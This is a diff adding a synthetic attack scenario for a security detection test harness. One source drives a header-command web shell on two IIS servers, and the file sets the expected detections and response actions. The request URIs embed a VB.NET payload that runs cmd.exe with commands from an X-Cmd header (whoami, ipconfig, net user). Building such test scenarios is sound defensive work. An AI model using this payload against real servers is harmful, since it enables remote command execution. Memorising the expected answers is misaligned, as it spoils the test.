@@ -1,0 +1,40 @@
+# Synthetic scenario (review 18 2026-12-13: the cap is per detection). One source drives a header-command web shell on
+# the Role hosting server stuweb105 AND, independently, on the ordinary class B server sis105 (two command requests in 7 min
+# on each = a corroborated AIA-05 High on each). The cap covers actions taken because of the hosting server's own
+# detections and actions against its addresses - it does NOT suppress the block that the sis105 detection justifies on its
+# own: the source is blocked on the strength of the sis105 evidence, and nothing acts on stuweb105.
+id: atk105_mixed_source_hosting_and_b_blocked_on_b
+kind: attack
+title: 'One source hits a hosting server and a non-hosting B server - blocked on the B evidence, no action on the hosting server'
+provenance:
+  - 'review 18 2026-12-13 (per-detection hosting cap); generalised, no case data'
+seed: 10505
+domain: corp.example.org
+assets:
+  - {host: stuweb105, ip: 192.0.2.205, site: students105.example.org, class: B, role: iis, os: WindowsServer2019, inventory_role: hosting}
+  - {host: sis105, ip: 192.0.2.215, site: apps105.example.org, class: B, role: iis, os: WindowsServer2019}
+actors:
+  op: 203.0.113.205
+events:
+  - {t: 0, type: web_request, host: stuweb105, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-Cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', headers: {X-Cmd: 'whoami /all'}, bytes: 3605}
+  - {t: 420, type: web_request, host: stuweb105, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-Cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', headers: {X-Cmd: 'ipconfig /all'}, bytes: 3605}
+  - {t: 900, type: web_request, host: sis105, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-Cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', headers: {X-Cmd: 'whoami /all'}, bytes: 3605}
+  - {t: 1320, type: web_request, host: sis105, src: op, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-Cmd”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', headers: {X-Cmd: 'net user'}, bytes: 3605}
+expected:
+  aia:
+    - {id: AIA-05, confidence: High, via: [web]}
+  # no host action anywhere (web evidence only); the IP block is required where the platform decides per detection
+  forbid_actions: [isolate, quarantine, kill, block-write, block-hold]
+  detector_expect:
+    analyzer: {require_actions: [block]}
+    'emu:sentinel': {require_actions: [block]}
+    'emu:logscale': {require_actions: [block]}
+    'emu:fortisiem': {require_actions: [block]}
+  top_confidence: High
+  target_class: B
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
